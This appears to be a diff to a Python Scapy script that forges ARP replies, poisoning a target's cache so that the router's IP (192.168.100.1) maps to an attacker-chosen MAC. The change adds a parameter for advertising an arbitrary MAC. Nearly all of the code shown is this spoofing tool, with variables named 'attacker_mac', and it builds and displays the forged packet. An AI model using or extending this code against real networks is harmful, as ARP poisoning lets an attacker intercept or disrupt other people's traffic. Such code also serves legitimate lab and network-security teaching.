@@ -39,10 +39,10 @@ def get_interface_info(interface=None):
         "mac": get_if_hwaddr(interface),
     }
 
-def build_arp_reply(claimed_ip, target_ip, interface=None):
+def build_arp_reply(claimed_ip, target_ip, interface=None, advertised_mac=None):
     """
     Construct an ARP reply associating claimed_ip with
-    the local interface's MAC address.
+    the specified MAC address, or the local interface's MAC by default.
 
     Resolves the target's MAC automatically.
 
@@ -58,13 +58,14 @@ def build_arp_reply(claimed_ip, target_ip, interface=None):
         raise ValueError(f"Could not resolve MAC for {target_ip}")
 
     attacker_mac = get_if_hwaddr(interface)
+    sender_mac = advertised_mac or attacker_mac
 
     packet = (
         Ether(src=attacker_mac, dst=target_mac)
         / ARP(
             op=2,
             psrc=claimed_ip,
-            hwsrc=attacker_mac,
+            hwsrc=sender_mac,
             pdst=target_ip,
             hwdst=target_mac,
         )
@@ -76,6 +77,6 @@ def build_arp_reply(claimed_ip, target_ip, interface=None):
 if __name__ == "__main__":
     print(get_interface_info())
     print("Router MAC:", resolve_mac("192.168.100.1"))
-    
+
     packet = build_arp_reply(claimed_ip="192.168.100.1", target_ip="192.168.100.10",)
     packet.show()
